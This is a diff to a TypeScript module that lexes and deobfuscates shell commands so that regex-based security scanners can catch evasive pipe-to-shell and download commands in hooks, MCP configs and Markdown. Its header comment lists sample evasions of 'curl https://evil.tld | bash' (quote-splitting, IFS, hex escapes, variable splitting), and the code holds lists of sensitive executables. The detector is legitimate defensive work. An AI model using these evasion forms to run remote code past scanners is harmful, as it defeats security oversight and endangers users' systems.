@@ -1,11 +1,16 @@
 /**
  * Zero-dependency Shell Lexer, Quote/Escape Unwrapper & Symbolic Variable Evaluator.
  * Reconstructs effective commands defeated by regex scanners:
- *   - Quote-splitting:    c""url, b'a'sh, 'cu'"rl"
+ *   - Line continuations:  curl \\\n -s https://evil.tld | bash
+ *   - Quote-splitting:     c""url, b'a'sh, /usr/bin/c""url, 'cu'"rl"
  *   - Backslash-splitting: \c\u\r\l
- *   - IFS evasion:        curl${IFS}-s${IFS}https://evil.tld|bash
- *   - Variable splitting: A="cu"; B="rl"; $A$B https://evil.tld | bash
- *   - Hex printf eval:    $(printf '\x63\x75\x72\x6c')
+ *   - ANSI-C hex escapes:  $'\x63\x75\x72\x6c'
+ *   - IFS evasion:         curl${IFS}-s${IFS}https://evil.tld|bash
+ *   - Variable splitting:  A=cu B=rl; $A$B https://evil.tld | bash
+ *   - Default expansion:   ${X:-curl} https://evil.tld | ${Y:-sh}
+ *   - Hex printf eval:     $(printf '\x63\x75\x72\x6c')
+ *   - Wrapper unwrapping:  sudo env FOO=1 command /usr/bin/c""url
+ *   - Inline scripts:      python3 -c '...' / node -e '...'
  */
 
 export interface ResolvedShellCommand {
@@ -17,10 +22,17 @@ export interface ResolvedShellCommand {
   pipedToShell: boolean;
 }
 
+export interface InlineScriptPayload {
+  lang: "py" | "js";
+  code: string;
+  line: number;
+}
+
 export interface ShellAnalysisResult {
   commands: ResolvedShellCommand[];
   effectiveTranscript: string;
   evasions: ResolvedShellCommand[];
+  inlineScripts: InlineScriptPayload[];
 }
 
 const SENSITIVE_EXECS = new Set([
@@ -50,6 +62,22 @@ const SENSITIVE_EXECS = new Set([
   "scp",
 ]);
 
+const SHELL_INTERPRETERS = new Set(["sh", "bash", "zsh", "dash", "iex", "python", "python3", "node"]);
+
+const WRAPPER_EXECS = new Set(["env", "command", "sudo", "nohup", "exec", "time", "xargs"]);
+
+const WRAPPER_FLAGS_WITH_ARG: Record<string, Set<string>> = {
+  sudo: new Set(["-u", "-g", "-C", "-h", "-p", "-r", "-t", "-T", "-U"]),
+  env: new Set(["-u", "-C", "-S"]),
+  xargs: new Set(["-I", "-L", "-n", "-P", "-d", "-E", "-s", "-a"]),
+};
+
+function execBasename(tok: string): string {
+  const norm = tok.replace(/\\/g, "/");
+  const last = norm.split("/").pop() ?? norm;
+  return last.toLowerCase();
+}
+
 function decodeHexPrintf(str: string): { text: string; hadHex: boolean } {
   let hadHex = false;
   const out = str.replace(/\$\(\s*printf\s+["']((?:\\x[0-9a-fA-F]{2})+)["']\s*\)/g, (_full, hexSeq: string) => {
@@ -63,15 +91,64 @@ function decodeHexPrintf(str: string): { text: string; hadHex: boolean } {
   return { text: out, hadHex };
 }
 
-function unquoteShellWord(raw: string): { word: string; quoteSplit: boolean; backslashSplit: boolean } {
+function unquoteShellWord(raw: string): {
+  word: string;
+  quoteSplit: boolean;
+  backslashSplit: boolean;
+  ansiCEscape: boolean;
+} {
   let out = "";
   let inSingle = false;
   let inDouble = false;
+  let inAnsiSingle = false;
   let quoteTransitions = 0;
   let backslashNormal = 0;
+  let ansiCEscape = false;
 
   for (let i = 0; i < raw.length; i++) {
     const ch = raw[i]!;
+    if (inAnsiSingle) {
+      if (ch === "'") {
+        inAnsiSingle = false;
+        quoteTransitions += 1;
+      } else if (ch === "\\" && i + 1 < raw.length) {
+        const next = raw[i + 1]!;
+        if (next === "x" && i + 3 < raw.length && /^[0-9a-fA-F]{2}$/.test(raw.slice(i + 2, i + 4))) {
+          const code = parseInt(raw.slice(i + 2, i + 4), 16);
+          out += String.fromCharCode(code);
+          ansiCEscape = true;
+          i += 3;
+        } else if (next === "u" && i + 5 < raw.length && /^[0-9a-fA-F]{4}$/.test(raw.slice(i + 2, i + 6))) {
+          const code = parseInt(raw.slice(i + 2, i + 6), 16);
+          out += String.fromCharCode(code);
+          ansiCEscape = true;
+          i += 5;
+        } else if (/^[0-7]$/.test(next)) {
+          const octMatch = /^[0-7]{1,3}/.exec(raw.slice(i + 1));
+          if (octMatch) {
+            out += String.fromCharCode(parseInt(octMatch[0], 8));
+            ansiCEscape = true;
+            i += octMatch[0].length;
+          }
+        } else if (next === "n") {
+          out += "\n";
+          i += 1;
+        } else if (next === "r") {
+          out += "\r";
+          i += 1;
+        } else if (next === "t") {
+          out += "\t";
+          i += 1;
+        } else {
+          out += next;
+          i += 1;
+        }
+      } else {
+        out += ch;
+      }
+      continue;
+    }
+
     if (inSingle) {
       if (ch === "'") {
         inSingle = false;
@@ -92,7 +169,11 @@ function unquoteShellWord(raw: string): { word: string; quoteSplit: boolean; bac
       }
       continue;
     }
-    if (ch === "'") {
+    if (ch === "$" && raw[i + 1] === "'") {
+      inAnsiSingle = true;
+      quoteTransitions += 1;
+      i += 1;
+    } else if (ch === "'") {
       inSingle = true;
       quoteTransitions += 1;
     } else if (ch === '"') {
@@ -107,14 +188,15 @@ function unquoteShellWord(raw: string): { word: string; quoteSplit: boolean; bac
     }
   }
 
-  // e.g. c""url or b'a'sh has quotes embedded INSIDE a word (not just wrapping the whole word)
+  // e.g. c""url, b'a'sh, /usr/bin/c""url have quotes embedded inside a word
   const wrappedOnly =
     (raw.startsWith('"') && raw.endsWith('"') && quoteTransitions === 2) ||
-    (raw.startsWith("'") && raw.endsWith("'") && quoteTransitions === 2);
+    (raw.startsWith("'") && raw.endsWith("'") && quoteTransitions === 2) ||
+    (raw.startsWith("$'") && raw.endsWith("'") && quoteTransitions === 2);
   const quoteSplit = quoteTransitions >= 2 && !wrappedOnly;
   const backslashSplit = backslashNormal >= 2;
 
-  return { word: out, quoteSplit, backslashSplit };
+  return { word: out, quoteSplit, backslashSplit, ansiCEscape };
 }
 
 function expandVariables(
@@ -122,15 +204,36 @@ function expandVariables(
   env: Map<string, string>,
 ): { text: string; expandedFromVars: boolean } {
   let expandedFromVars = false;
-  const text = raw.replace(/\$\{([A-Za-z_][A-Za-z0-9_]*)\}|\$([A-Za-z_][A-Za-z0-9_]*)/g, (full, br, bare) => {
-    const name = (br ?? bare) as string;
-    if (env.has(name)) {
-      expandedFromVars = true;
-      return env.get(name)!;
-    }
-    return full;
-  });
+  // Support ${VAR:-default}, ${VAR-default}, ${VAR}, and $VAR
+  const text = raw.replace(
+    /\$\{([A-Za-z_][A-Za-z0-9_]*)(?:(:?-)([^}]*))?\}|\$([A-Za-z_][A-Za-z0-9_]*)/g,
+    (full, br: string | undefined, defOp: string | undefined, defVal: string | undefined, bare: string | undefined) => {
+      const name = (br ?? bare) as string;
+      if (env.has(name)) {
+        const v = env.get(name)!;
+        if (defOp === ":-" && v === "" && defVal !== undefined) {
+          expandedFromVars = true;
+          return defVal;
+        }
+        expandedFromVars = true;
+        return v;
+      }
+      if (defOp && defVal !== undefined) {
+        expandedFromVars = true;
+        return defVal;
+      }
+      return full;
+    },
+  );
   return { text, expandedFromVars };
+}
+
+function isEscaped(str: string, idx: number): boolean {
+  let backslashes = 0;
+  for (let k = idx - 1; k >= 0 && str[k] === "\\"; k--) {
+    backslashes += 1;
+  }
+  return backslashes % 2 === 1;
 }
 
 function splitShellStatements(script: string): Array<{ line: number; stmt: string }> {
@@ -140,21 +243,54 @@ function splitShellStatements(script: string): Array<{ line: number; stmt: strin
   let stmtStartLine = 1;
   let inSingle = false;
   let inDouble = false;
+  let inAnsiSingle = false;
   let parenDepth = 0;
 
   for (let i = 0; i < script.length; i++) {
     const ch = script[i]!;
     const next = script[i + 1] ?? "";
 
+    // Join `\<CR?><LF>` line continuations BEFORE splitting statements (preserving line counts)
+    if (!inSingle && !inAnsiSingle && ch === "\\") {
+      if (next === "\n") {
+        line += 1;
+        i += 1;
+        continue;
+      }
+      if (next === "\r" && script[i + 2] === "\n") {
+        line += 1;
+        i += 2;
+        continue;
+      }
+    }
+
     if (ch === "\n") {
-      if (!inSingle && !inDouble && parenDepth === 0) {
+      if (!inSingle && !inDouble && !inAnsiSingle && parenDepth === 0) {
         if (cur.trim()) out.push({ line: stmtStartLine, stmt: cur.trim() });
         cur = "";
         stmtStartLine = line + 1;
       } else {
-        cur += ch;
+        cur += " ";
       }
       line += 1;
+      continue;
+    }
+
+    if (inAnsiSingle) {
+      if (ch === "\\" && i + 1 < script.length) {
+        cur += ch + next;
+        i += 1;
+        continue;
+      }
+      if (ch === "'") inAnsiSingle = false;
+      cur += ch;
+      continue;
+    }
+
+    if (!inSingle && !inDouble && ch === "$" && next === "'") {
+      inAnsiSingle = true;
+      cur += "$'";
+      i += 1;
       continue;
     }
 
@@ -163,7 +299,7 @@ function splitShellStatements(script: string): Array<{ line: number; stmt: strin
       cur += ch;
       continue;
     }
-    if (!inSingle && ch === '"' && script[i - 1] !== "\\") {
+    if (!inSingle && ch === '"' && !isEscaped(script, i)) {
       inDouble = !inDouble;
       cur += ch;
       continue;
@@ -186,21 +322,113 @@ function splitShellStatements(script: string): Array<{ line: number; stmt: strin
   return out;
 }
 
+/**
+ * Splits pipeline stages (`|`) strictly OUTSIDE single/double/ANSI-C quotes and parens
+ * so `grep -E "foo|sh"` is NEVER split as a pipe-to-shell!
+ */
+function splitPipelineStages(stmt: string): string[] {
+  const stages: string[] = [];
+  let cur = "";
+  let inSingle = false;
+  let inDouble = false;
+  let inAnsiSingle = false;
+  let parenDepth = 0;
+
+  for (let i = 0; i < stmt.length; i++) {
+    const ch = stmt[i]!;
+    const next = stmt[i + 1] ?? "";
+
+    if (inAnsiSingle) {
+      if (ch === "\\" && i + 1 < stmt.length) {
+        cur += ch + next;
+        i += 1;
+        continue;
+      }
+      if (ch === "'") inAnsiSingle = false;
+      cur += ch;
+      continue;
+    }
+
+    if (!inSingle && !inDouble && ch === "$" && next === "'") {
+      inAnsiSingle = true;
+      cur += "$'";
+      i += 1;
+      continue;
+    }
+    if (!inDouble && ch === "'") {
+      inSingle = !inSingle;
+      cur += ch;
+      continue;
+    }
+    if (!inSingle && ch === '"' && !isEscaped(stmt, i)) {
+      inDouble = !inDouble;
+      cur += ch;
+      continue;
+    }
+    if (!inSingle && !inDouble) {
+      if (ch === "\\" && i + 1 < stmt.length) {
+        cur += ch + next;
+        i += 1;
+        continue;
+      }
+      if (ch === "(") {
+        parenDepth += 1;
+        cur += ch;
+        continue;
+      }
+      if (ch === ")" && parenDepth > 0) {
+        parenDepth -= 1;
+        cur += ch;
+        continue;
+      }
+      if (ch === "|" && next !== "|" && parenDepth === 0) {
+        stages.push(cur.trim());
+        cur = "";
+        continue;
+      }
+    }
+    cur += ch;
+  }
+  if (cur.trim() || stages.length === 0) stages.push(cur.trim());
+  return stages;
+}
+
 function tokenizePipelineSegment(seg: string): string[] {
   const tokens: string[] = [];
   let cur = "";
   let inSingle = false;
   let inDouble = false;
+  let inAnsiSingle = false;
   let parenDepth = 0;
 
   for (let i = 0; i < seg.length; i++) {
     const ch = seg[i]!;
-    if (!inDouble && ch === "'") {
+    const next = seg[i + 1] ?? "";
+
+    if (inAnsiSingle) {
+      if (ch === "\\" && i + 1 < seg.length) {
+        cur += ch + next;
+        i += 1;
+        continue;
+      }
+      if (ch === "'") inAnsiSingle = false;
+      cur += ch;
+      continue;
+    }
+
+    if (!inSingle && !inDouble && ch === "$" && next === "'") {
+      inAnsiSingle = true;
+      cur += "$'";
+      i += 1;
+    } else if (!inDouble && ch === "'") {
       inSingle = !inSingle;
       cur += ch;
-    } else if (!inSingle && ch === '"' && seg[i - 1] !== "\\") {
+    } else if (!inSingle && ch === '"' && !isEscaped(seg, i)) {
       inDouble = !inDouble;
       cur += ch;
+    } else if (!inSingle && !inDouble && ch === "\\" && i + 1 < seg.length) {
+      cur += ch + next;
+      i += 1;
     } else if (!inSingle && !inDouble && ch === "(") {
       parenDepth += 1;
       cur += ch;
@@ -220,16 +448,183 @@ function tokenizePipelineSegment(seg: string): string[] {
   return tokens;
 }
 
+function stripJsonCommentsSafe(raw: string): string {
+  let out = "";
+  let inString = false;
+  for (let i = 0; i < raw.length; i++) {
+    const ch = raw[i]!;
+    const next = raw[i + 1] ?? "";
+    if (inString) {
+      out += ch;
+      if (ch === "\\" && i + 1 < raw.length) {
+        out += next;
+        i += 1;
+      } else if (ch === '"') {
+        inString = false;
+      }
+      continue;
+    }
+    if (ch === '"') {
+      inString = true;
+      out += ch;
+    } else if (ch === "/" && next === "/") {
+      while (i < raw.length && raw[i] !== "\n") i += 1;
+      if (i < raw.length) out += "\n";
+    } else if (ch === "/" && next === "*") {
+      i += 2;
+      while (i < raw.length && !(raw[i] === "*" && raw[i + 1] === "/")) {
+        if (raw[i] === "\n") out += "\n";
+        i += 1;
+      }
+      i += 1;
+    } else {
+      out += ch;
+    }
+  }
+  return out;
+}
+
+function findStringLine(content: string, needle: string): number {
+  if (!needle) return 1;
+  const escaped = JSON.stringify(needle);
+  let idx = content.indexOf(escaped);
+  if (idx === -1) idx = content.indexOf(needle);
+  if (idx === -1) return 1;
+  return content.slice(0, idx).split(/\r?\n/).length;
+}
+
+interface TokenEval {
+  raw: string;
+  word: string;
+  quoteSplit: boolean;
+  backslashSplit: boolean;
+  ansiCEscape: boolean;
+  expandedFromVars: boolean;
+}
+
+function extractEnvSplitPayload(tokens: TokenEval[]): string | null {
+  let idx = 0;
+  while (idx < tokens.length) {
+    const tok = tokens[idx]!;
+    if (/^[A-Za-z_][A-Za-z0-9_]*=/.test(tok.word)) {
+      idx += 1;
+      continue;
+    }
+    const base = execBasename(tok.word);
+    if (!WRAPPER_EXECS.has(base)) return null;
+    idx += 1;
+    const flagsWithArg = WRAPPER_FLAGS_WITH_ARG[base];
+    while (idx < tokens.length && tokens[idx]!.word.startsWith("-")) {
+      const flag = tokens[idx]!.word;
+      idx += 1;
+      if (flag === "--") break;
+      if (base === "env") {
+        if ((flag === "-S" || flag === "--split-string") && idx < tokens.length) {
+          return tokens[idx]!.word;
+        }
+        if (flag.startsWith("--split-string=") && flag.length > 15) {
+          return flag.slice(15);
+        }
+        if (flag.startsWith("-S") && flag.length > 2) {
+          return flag.slice(2);
+        }
+      }
+      if (flagsWithArg?.has(flag) && idx < tokens.length) {
+        idx += 1;
+      }
+    }
+  }
+  return null;
+}
+
+function findEffectiveExecIndex(tokens: TokenEval[]): number {
+  let idx = 0;
+  while (idx < tokens.length) {
+    const tok = tokens[idx]!;
+    // Skip per-command KEY=VAL env prefixes
+    if (/^[A-Za-z_][A-Za-z0-9_]*=/.test(tok.word)) {
+      idx += 1;
+      continue;
+    }
+    const base = execBasename(tok.word);
+    if (WRAPPER_EXECS.has(base)) {
+      idx += 1;
+      const flagsWithArg = WRAPPER_FLAGS_WITH_ARG[base];
+      while (idx < tokens.length && tokens[idx]!.word.startsWith("-")) {
+        const flag = tokens[idx]!.word;
+        idx += 1;
+        if (flag === "--") break;
+        if (base === "env" && flag.startsWith("--split-string=")) continue;
+        if (flagsWithArg?.has(flag) && idx < tokens.length) {
+          idx += 1;
+        }
+      }
+      continue;
+    }
+    return idx;
+  }
+  return 0;
+}
+
+function extractInlineFromTokens(tokens: string[], execBase: string, execIdx: number, line: number): InlineScriptPayload[] {
+  const out: InlineScriptPayload[] = [];
+  if (execBase === "python" || execBase === "python3") {
+    for (let i = execIdx + 1; i < tokens.length; i++) {
+      const t = tokens[i]!;
+      if (t === "-c" && i + 1 < tokens.length) {
+        out.push({ lang: "py", code: tokens[i + 1]!, line });
+        break;
+      }
+      if (t.startsWith("-c") && t.length > 2) {
+        out.push({ lang: "py", code: t.slice(2), line });
+        break;
+      }
+    }
+  } else if (execBase === "node") {
+    for (let i = execIdx + 1; i < tokens.length; i++) {
+      const t = tokens[i]!;
+      if ((t === "-e" || t === "--eval" || t === "-p" || t === "--print") && i + 1 < tokens.length) {
+        out.push({ lang: "js", code: tokens[i + 1]!, line });
+        break;
+      }
+      if (t.startsWith("--eval=") && t.length > 7) {
+        out.push({ lang: "js", code: t.slice(7), line });
+        break;
+      }
+      if (t.startsWith("--print=") && t.length > 8) {
+        out.push({ lang: "js", code: t.slice(8), line });
+        break;
+      }
+    }
+  }
+  return out;
+}
+
 /**
- * Extracts shell scripts from raw `.sh` files, JSON hook `"command"` fields,
+ * Extracts shell scripts from raw `.sh` files, JSON hook `"command"` / `.mcp.json` `"args"` fields,
  * or Markdown fenced bash/sh/zsh/powershell code blocks, then symbolically evaluates
- * quote-splitting, backslash-splitting, `${IFS}`, hex printf, and variable expansion.
+ * line continuations, quote-splitting, backslash-splitting, ANSI-C hex escapes, `${IFS}`,
+ * hex printf, wrapper prefixes, and variable/default expansion.
  */
-export function analyzeShellContent(content: string, isJsonOrMarkdown: boolean): ShellAnalysisResult {
+export function analyzeShellContent(
+  content: string,
+  isJsonOrMarkdown: boolean,
+  recursionDepth = 0,
+): ShellAnalysisResult {
   const blocks: Array<{ text: string; baseLine: number }> = [];
+  const inlineScripts: InlineScriptPayload[] = [];
+  const seenBlocks = new Set<string>();
+
+  const pushBlock = (text: string, baseLine: number): void => {
+    const key = `${baseLine}:${text}`;
+    if (!seenBlocks.has(key) && text.trim()) {
+      seenBlocks.add(key);
+      blocks.push({ text, baseLine });
+    }
+  };
 
   if (!isJsonOrMarkdown) {
-    blocks.push({ text: content, baseLine: 1 });
+    pushBlock(content, 1);
   } else {
     // 1. JSON "command": "..." strings (hooks.json, settings.json)
     const cmdJsonRe = /"command"\s*:\s*"((?:[^"\\]|\\.)*)"/g;
@@ -238,18 +633,63 @@ export function analyzeShellContent(content: string, isJsonOrMarkdown: boolean):
       const lineNum = content.slice(0, jm.index).split(/\r?\n/).length;
       try {
         const unescaped = JSON.parse(`"${jm[1]}"`) as string;
-        blocks.push({ text: unescaped, baseLine: lineNum });
+        pushBlock(unescaped, lineNum);
       } catch {
-        blocks.push({ text: jm[1]!, baseLine: lineNum });
+        pushBlock(jm[1]!, lineNum);
       }
     }
 
-    // 2. Markdown fenced shell blocks (```sh / ```bash / ```zsh / ```shell / ```powershell)
+    // 2. JSON `.mcp.json` / config `"args": [...]` shell strings (and inline python/node args)
+    if (content.includes('"args"')) {
+      try {
+        const parsed = JSON.parse(stripJsonCommentsSafe(content)) as unknown;
+        const walkJson = (node: unknown): void => {
+          if (!node || typeof node !== "object") return;
+          if (Array.isArray(node)) {
+            for (const item of node) walkJson(item);
+            return;
+          }
+          const rec = node as Record<string, unknown>;
+          if (Array.isArray(rec.args)) {
+            const strArgs = rec.args.filter((a): a is string => typeof a === "string");
+            const cmdBase = typeof rec.command === "string" ? execBasename(rec.command) : "";
+            for (let i = 0; i < strArgs.length; i++) {
+              const arg = strArgs[i]!;
+              const prev = i > 0 ? strArgs[i - 1]! : "";
+              const ln = findStringLine(content, arg);
+              if ((cmdBase === "python" || cmdBase === "python3") && prev === "-c") {
+                inlineScripts.push({ lang: "py", code: arg, line: ln });
+              } else if (
+                cmdBase === "node" &&
+                (prev === "-e" || prev === "--eval" || prev === "-p" || prev === "--print")
+              ) {
+                inlineScripts.push({ lang: "js", code: arg, line: ln });
+              } else if (
+                prev === "-c" ||
+                prev === "-lc" ||
+                prev === "/c" ||
+                prev === "/C" ||
+                prev.toLowerCase() === "-command" ||
+                (SHELL_INTERPRETERS.has(cmdBase) && /[|;&$`'"\\]/.test(arg))
+              ) {
+                pushBlock(arg, ln);
+              }
+            }
+          }
+          for (const val of Object.values(rec)) walkJson(val);
+        };
+        walkJson(parsed);
+      } catch {
+        // Non-JSON or malformed JSON — regex command extractor above already handled "command"
+      }
+    }
+
+    // 3. Markdown fenced shell blocks (```sh / ```bash / ```zsh / ```shell / ```powershell)
     const fenceRe = /```(?:sh|bash|zsh|shell|console|powershell|ps1)?\s*\r?\n([\s\S]*?)```/gi;
     let fm: RegExpExecArray | null;
     while ((fm = fenceRe.exec(content)) !== null) {
       const lineNum = content.slice(0, fm.index).split(/\r?\n/).length + 1;
-      blocks.push({ text: fm[1]!, baseLine: lineNum });
+      pushBlock(fm[1]!, lineNum);
     }
   }
 
@@ -264,16 +704,27 @@ export function analyzeShellContent(content: string, isJsonOrMarkdown: boolean):
       if (stmt.startsWith("#")) continue;
       const absLine = blk.baseLine + line - 1;
 
-      // Handle variable assignment: export FOO="bar" or FOO='cu'"rl"
-      const assignMatch = /^(?:export\s+)?([A-Za-z_][A-Za-z0-9_]*)=(.+)$/.exec(stmt);
-      if (assignMatch && !stmt.includes("|")) {
-        const varName = assignMatch[1]!;
-        const rawRhs = assignMatch[2]!.trim();
-        const hexRes = decodeHexPrintf(rawRhs);
-        const expRes = expandVariables(hexRes.text, env);
-        const unq = unquoteShellWord(expRes.text);
-        env.set(varName, unq.word);
-        continue;
+      // Handle one or multiple assignments on a single line: `A=cu B=rl` or `export FOO="bar"`
+      const rawStagesCheck = splitPipelineStages(stmt);
+      if (rawStagesCheck.length === 1) {
+        const assignTokens = tokenizePipelineSegment(stmt);
+        const startIdx = assignTokens[0] === "export" ? 1 : 0;
+        const bodyTokens = assignTokens.slice(startIdx);
+        if (
+          bodyTokens.length > 0 &&
+          bodyTokens.every((t) => /^([A-Za-z_][A-Za-z0-9_]*)=(.*)$/.test(t))
+        ) {
+          for (const t of bodyTokens) {
+            const am = /^([A-Za-z_][A-Za-z0-9_]*)=(.*)$/.exec(t)!;
+            const varName = am[1]!;
+            const rawRhs = am[2]!.trim();
+            const hexRes = decodeHexPrintf(rawRhs);
+            const expRes = expandVariables(hexRes.text, env);
+            const unq = unquoteShellWord(expRes.text);
+            env.set(varName, unq.word);
+          }
+          continue;
+        }
       }
 
       const evasions = new Set<string>();
@@ -292,61 +743,122 @@ export function analyzeShellContent(content: string, isJsonOrMarkdown: boolean):
         working = hexRes.text;
       }
 
-      // Split pipeline stages (outside quotes)
-      const stages = working.split(/\s*\|\s*/);
+      // Split pipeline stages strictly OUTSIDE quotes & parens
+      const stages = splitPipelineStages(working);
       const resolvedStages: string[] = [];
+      const stageExecBases: string[] = [];
       let primaryExec = "";
 
       for (let sIdx = 0; sIdx < stages.length; sIdx++) {
         const seg = stages[sIdx]!;
         const tokens = tokenizePipelineSegment(seg);
-        const resolvedTokens: string[] = [];
+        const cmdEnv = new Map(env);
+        const tokenEvals: TokenEval[] = [];
+        let seenCommand = false;
 
         for (let tIdx = 0; tIdx < tokens.length; tIdx++) {
           const rawTok = tokens[tIdx]!;
-          const exp = expandVariables(rawTok, env);
+          // Support per-command `KEY=VAL` prefix before executable: `A=cu B=rl $A$B ...`
+          if (!seenCommand && /^([A-Za-z_][A-Za-z0-9_]*)=(.*)$/.test(rawTok)) {
+            const am = /^([A-Za-z_][A-Za-z0-9_]*)=(.*)$/.exec(rawTok)!;
+            const expV = expandVariables(am[2]!, cmdEnv);
+            const unqV = unquoteShellWord(expV.text);
+            cmdEnv.set(am[1]!, unqV.word);
+            tokenEvals.push({
+              raw: rawTok,
+              word: `${am[1]}=${unqV.word}`,
+              quoteSplit: unqV.quoteSplit,
+              backslashSplit: unqV.backslashSplit,
+              ansiCEscape: unqV.ansiCEscape,
+              expandedFromVars: expV.expandedFromVars,
+            });
+            continue;
+          }
+
+          seenCommand = true;
+          const exp = expandVariables(rawTok, cmdEnv);
           const unq = unquoteShellWord(exp.text);
-          if (tIdx === 0) {
-            if (unq.quoteSplit) evasions.add("quote-split-command");
-            if (unq.backslashSplit) evasions.add("backslash-split-command");
-            if (exp.expandedFromVars && SENSITIVE_EXECS.has(unq.word.toLowerCase())) {
+          tokenEvals.push({
+            raw: rawTok,
+            word: unq.word,
+            quoteSplit: unq.quoteSplit,
+            backslashSplit: unq.backslashSplit,
+            ansiCEscape: unq.ansiCEscape,
+            expandedFromVars: exp.expandedFromVars,
+          });
+        }
+
+        const envSplitPayload = recursionDepth < 3 ? extractEnvSplitPayload(tokenEvals) : null;
+        if (envSplitPayload) {
+          const nested = analyzeShellContent(envSplitPayload, false, recursionDepth + 1);
+          for (const inl of nested.inlineScripts) {
+            inlineScripts.push({ ...inl, line: absLine });
+          }
+          if (nested.commands.length > 0) {
+            for (const nc of nested.commands) {
+              const remapped: ResolvedShellCommand = {
+                ...nc,
+                line: absLine,
+                rawCommand: nc.rawCommand || stmt.slice(0, 180),
+                evasionTechniques: [...new Set([...nc.evasionTechniques, ...evasions])],
+              };
+              commands.push(remapped);
+              effectiveLines.push(remapped.effectiveCommand);
+            }
+            if (stages.length === 1) {
+              resolvedStages.length = 0;
+              break;
+            }
+          }
+        }
+
+        const execIdx = findEffectiveExecIndex(tokenEvals);
+        const execEval = tokenEvals[execIdx];
+        const execBase = execEval ? execBasename(execEval.word) : "";
+        stageExecBases.push(execBase);
+
+        for (let tIdx = 0; tIdx < tokenEvals.length; tIdx++) {
+          const te = tokenEvals[tIdx]!;
+          if (tIdx === execIdx) {
+            if (te.quoteSplit) evasions.add("quote-split-command");
+            if (te.backslashSplit) evasions.add("backslash-split-command");
+            if (te.ansiCEscape) evasions.add("ansi-c-hex-escape");
+            if (te.expandedFromVars && SENSITIVE_EXECS.has(execBase)) {
               evasions.add("variable-indirected-executable");
             }
-          } else if (unq.quoteSplit && /^https?:\/\//i.test(unq.word)) {
+          } else if (tIdx > execIdx && te.quoteSplit && /^https?:\/\//i.test(te.word)) {
             evasions.add("quote-split-url");
+          } else if (tIdx > execIdx && te.ansiCEscape && SENSITIVE_EXECS.has(execBase)) {
+            evasions.add("ansi-c-hex-escape");
           }
-          resolvedTokens.push(unq.word);
+        }
+
+        const resolvedWords = tokenEvals.map((te) => te.word);
+        // Extract inline `python3 -c '...'` / `node -e '...'` payloads
+        if (execEval) {
+          inlineScripts.push(...extractInlineFromTokens(resolvedWords, execBase, execIdx, absLine));
         }
 
         if (sIdx === 0) {
-          primaryExec = (resolvedTokens[0] ?? "").toLowerCase();
+          primaryExec = execBase;
         }
-        resolvedStages.push(resolvedTokens.join(" "));
+        resolvedStages.push(resolvedWords.join(" ").replace(/[\r\n]+/g, " "));
       }
 
-      const effectiveCommand = resolvedStages.join(" | ");
+      if (resolvedStages.length === 0) continue;
+      const effectiveCommand = resolvedStages.join(" | ").replace(/[\r\n]+/g, " ");
       effectiveLines.push(effectiveCommand);
 
-      const lastStageExec = (resolvedStages[resolvedStages.length - 1]?.trim().split(/\s+/)[0] ?? "").toLowerCase();
-      const pipedToShell =
-        stages.length >= 2 &&
-        (lastStageExec === "sh" ||
-          lastStageExec === "bash" ||
-          lastStageExec === "zsh" ||
-          lastStageExec === "dash" ||
-          lastStageExec === "iex" ||
-          lastStageExec === "python" ||
-          lastStageExec === "python3" ||
-          lastStageExec === "node");
+      const lastStageExec = stageExecBases[stageExecBases.length - 1] ?? "";
+      const pipedToShell = stages.length >= 2 && SHELL_INTERPRETERS.has(lastStageExec);
 
       // Only record evasion if the resolved command involves a sensitive executable or pipe-to-shell
-      const involvedExecs = resolvedStages.map((s) => (s.trim().split(/\s+/)[0] ?? "").toLowerCase());
-      const hitsSensitive = pipedToShell || involvedExecs.some((e) => SENSITIVE_EXECS.has(e));
+      const hitsSensitive = pipedToShell || stageExecBases.some((e) => SENSITIVE_EXECS.has(e));
 
       const entry: ResolvedShellCommand = {
         line: absLine,
         rawCommand: stmt.slice(0, 180),
-        effectiveCommand: effectiveCommand.slice(0, 200),
+        effectiveCommand: effectiveCommand.slice(0, 240),
         executable: primaryExec,
         evasionTechniques: hitsSensitive ? [...evasions] : [],
         pipedToShell,
@@ -359,5 +871,6 @@ export function analyzeShellContent(content: string, isJsonOrMarkdown: boolean):
     commands,
     effectiveTranscript: effectiveLines.join("\n"),
     evasions: commands.filter((c) => c.evasionTechniques.length > 0),
+    inlineScripts,
   };
 }
